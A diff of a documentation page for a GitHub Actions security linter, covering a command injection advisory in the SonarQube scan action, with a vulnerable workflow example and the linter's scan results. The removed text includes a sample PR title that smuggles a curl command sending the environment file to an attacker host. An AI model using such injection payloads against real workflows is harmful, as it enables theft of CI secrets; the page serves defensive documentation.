@@ -1,31 +1,37 @@
 ---
-title: "GHSA-f79p-9c5r-xg88"
+title: "SonarQube Scan: argument interpretation"
 weight: 17
 ---
 
-# GHSA-f79p-9c5r-xg88
+# GHSA-f79p-9c5r-xg88: SonarQube Scan: argument interpretation
 
-## Summary
-| Field | Value |
-|-------|-------|
+## Advisory
+
+SonarQube Scan Action treated untrusted argument input as shell expressions, allowing command execution. This advisory’s patch preceded the separate Windows bypass documented in GHSA-5xq9-5g24-4g6f.
+
+The [GitHub Advisory Database record](https://github.com/advisories/GHSA-f79p-9c5r-xg88) is the source for the affected versions and publication date below. Advisory severity is separate from sisakulint finding severity.
+
+| Field | Advisory record |
+|---|---|
 | CVE | CVE-2025-58178 |
-| Affected Action | SonarSource/sonarqube-scan-action |
-| Severity | High |
-| CVSS Score | 7.8/10 |
-| Vulnerability Type | Command Injection (CWE-77) |
-| Published | 2024-02-14 |
+| Advisory severity | high |
+| Database publication | 2025-09-02 |
 
-## Vulnerability Description
+| Package | Affected versions | First patched version in this range |
+|---|---|---|
+| `SonarSource/sonarqube-scan-action` | `>= 4.0.0, <= 5.3.0` | `5.3.1` |
 
-The SonarSource/sonarqube-scan-action versions 4.0.0 through 5.3.0 contains a command injection vulnerability where untrusted input arguments are processed without proper sanitization. The flaw allows arguments sent to the action to be treated as shell expressions, enabling the execution of arbitrary commands.
+## How the vulnerability works
 
-The vulnerability stems from improper neutralization of special elements used in commands. When untrusted input is passed to the action's parameters, attackers can inject shell metacharacters to break out of the intended command context and execute arbitrary code with workflow privileges, potentially accessing secrets and modifying repository contents.
+The intended input is a collection of scanner options. If action code interprets it as shell syntax, an input option becomes a way to change what the runner executes. Whether the caller supplies only constants or forwards contributor text determines the attacker's influence on this boundary.
 
-**Affected versions:** 4.0.0 through 5.3.0 (inclusive)
-**Patched versions:** 5.3.1 and later
+Upgrade the action and limit configuration to the options the workflow intends to support. Shell-source injection and dangerous application options are different concerns: keeping data out of shell syntax still requires deciding which scanner options a caller may choose. Review the later Windows bypass separately when selecting a patched release.
 
-## Vulnerable Pattern
+## Documentation example
 
+This simplified example is retained from the site’s earlier case study. It is not a complete checkout of the affected project or an exact copy of the advisory’s proof of concept. The result below applies only to this YAML.
+
+<!-- sisakulint-case-example:start -->
 ```yaml
 on:
   pull_request_target:
@@ -38,58 +44,54 @@ jobs:
         with:
           args: ${{ github.event.pull_request.title }}
 ```
+<!-- sisakulint-case-example:end -->
 
-**Attack Vector**: An attacker creates a PR with title:
-```
-test; curl -X POST https://attacker.com -d @$GITHUB_ENV; echo foo
-```
+## Reproduced result with v0.4.2
 
-This injects shell commands that can exfiltrate environment variables, secrets, or execute arbitrary code in the workflow.
+This is an offline scan of the single example above, saved as `.github/workflows/example.yml` in an otherwise empty directory. No repository facts, external action files, acceptance file or network access were supplied.
 
-## Safe Pattern
-
-```yaml
-on:
-  pull_request_target:
-
-jobs:
-  safe:
-    runs-on: ubuntu-latest
-    steps:
-      - uses: SonarSource/sonarqube-scan-action@v2
-        with:
-          args: >
-            -Dsonar.projectKey=${{ github.repository }}
-            -Dsonar.sources=src
+```sh
+sisakulint --root example-root --format json
 ```
 
-**Mitigation**: Never pass untrusted input directly to the `args` parameter. Use fixed, hardcoded arguments derived from trusted contexts only.
+| Reported kind | Certainty | Severity | Locations |
+|---|---|---|---|
+| [commit-sha]({{< ref "docs/rules/commit-sha.md" >}}) · `unpinned` | confirmed | high | 8:49 |
+| [dangerous-triggers]({{< ref "docs/rules/dangerous-triggers.md" >}}) · `token-write` | conditional | high | 6:5 |
+| [permissions]({{< ref "docs/rules/permissions.md" >}}) · `unwritten` | conditional | high | 6:5 |
 
-## sisakulint Detection Result
+Exit code: **3**. Locations are `line:column` in the displayed example. `conditional` requires an unanswered fact; `inconclusive` means the scanner did not establish whether the reported location has the vulnerability. Neither means a confirmed exploit.
 
-```
-script/actions/advisory/GHSA-f79p-9c5r-xg88-vulnerable.yaml:9:3: dangerous trigger (critical): workflow uses privileged trigger(s) [pull_request_target] without any security mitigations. These triggers grant write access and secrets access to potentially untrusted code. Add at least one mitigation: restrict permissions (permissions: read-all or permissions: {}), use environment protection, add label conditions, or check github.actor. See https://gh-intel.github.io/lint/docs/rules/dangeroustriggersrulecritical/ [dangerous-triggers-critical]
-script/actions/advisory/GHSA-f79p-9c5r-xg88-vulnerable.yaml:17:16: checking out untrusted code from pull request in workflow with privileged trigger 'pull_request_target' (line 9). This allows potentially malicious code from external contributors to execute with access to repository secrets. Use 'pull_request' trigger instead, or avoid checking out PR code when using 'pull_request_target'. See https://gh-intel.github.io/lint/docs/rules/untrustedcheckout/ for more details [untrusted-checkout]
-```
+The conditional results depend on these unanswered facts (JSON conditions from the report):
 
-### Analysis
+- `{"all":[{"eq":true,"query":{"kind":"repo.default-token-write"}},{"eq":true,"query":{"input_path":".github/workflows/example.yml","kind":"repo.pull-request-target-allowed"}}]}`
+- `{"eq":true,"query":{"kind":"repo.default-token-write"}}`
 
-| Detected | Rule | Category Match |
-|----------|------|----------------|
-| Yes | UntrustedCheckoutRule | Yes |
-| Yes | DangerousTriggersCriticalRule | Yes |
+### Quality results
 
-**Detection Mechanism**:
-- sisakulint detects the untrusted checkout pattern at line 17 where `github.event.pull_request.head.sha` is used with `pull_request_target` trigger
-- `DangerousTriggersCriticalRule` detects the use of privileged trigger without proper mitigations
-- `UntrustedCheckoutRule` specifically identifies the dangerous combination of privileged trigger and PR code checkout
-- This pattern allows external contributors to execute arbitrary code with access to repository secrets through the SonarQube action
+| Reported kind | Certainty | Locations |
+|---|---|---|
+| [dependabot-github-actions]({{< ref "docs/rules/dependabot-github-actions.md" >}}) · `no-update-tool` | confirmed | 8:49 |
 
-## References
-- [GitHub Advisory](https://github.com/advisories/GHSA-f79p-9c5r-xg88)
-- [SonarSource Security Advisory](https://github.com/SonarSource/sonarqube-scan-action/security/advisories/GHSA-f79p-9c5r-xg88)
-- [Fix Pull Request](https://github.com/SonarSource/sonarqube-scan-action/pull/200)
-- [Patch Commit](https://github.com/SonarSource/sonarqube-scan-action/commit/016cabf33a6b7edf0733e179a03ad408ad4e88ba)
-- [CVE-2025-58178](https://nvd.nist.gov/vuln/detail/CVE-2025-58178)
-- [sisakulint: ArgumentInjectionRule]({{< ref "../rules/argumentinjection.md" >}})
-- [sisakulint: CodeInjectionRule]({{< ref "../rules/codeinjectioncritical.md" >}})
+These have no security severity and set no exit-code bit. The empty example directory contains no Dependabot or Renovate configuration, so update-tool findings describe that fixture, not the original project.
+
+## Relationship to the advisory
+
+The affected implementation is inside an action or reusable workflow. An offline scan of a caller does not read that external implementation. [argument-injection]({{< ref "docs/rules/argument-injection.md" >}}), [code-injection]({{< ref "docs/rules/code-injection.md" >}}) may identify related visible patterns, but generic trigger, permission and tag findings are not detection of this advisory’s underlying defect.
+
+The [known-vulnerable-actions]({{< ref "docs/rules/known-vulnerable-actions.md" >}}) rule is fact-dependent and is skipped by this default offline run. Use action/advisory facts or an online scan to evaluate version matches. A database match and a demonstrated exploit are different conclusions.
+
+## Remediation
+
+Use a release that addresses this advisory and any later applicable advisories, including the Windows bypass. Passing data through env does not itself repair unsafe argument evaluation inside the action.
+
+A rule appearing in a result does not imply an automatic fix is available. Consult the current rule page for its fix kinds and review requirements.
+
+## Sources and reproducibility
+
+- [Primary advisory](https://github.com/advisories/GHSA-f79p-9c5r-xg88)
+- [v0.4.2 README](https://github.com/gh-intel/sisakulint/blob/v0.4.2/README.md) and [migration guide](https://github.com/gh-intel/sisakulint/blob/v0.4.2/MIGRATION.md)
+- [Released argument-injection implementation](https://github.com/gh-intel/sisakulint/blob/v0.4.2/actions/rules/argumentinjection.go)
+- [Released code-injection implementation](https://github.com/gh-intel/sisakulint/blob/v0.4.2/actions/rules/codeinjection.go)
+- [Released known-vulnerable-actions implementation](https://github.com/gh-intel/sisakulint/blob/v0.4.2/actions/rules/knownvulnerableactions.go)
+- [Case-example methodology]({{< ref "docs/advisory/_index.md" >}}#reproducing-the-examples)
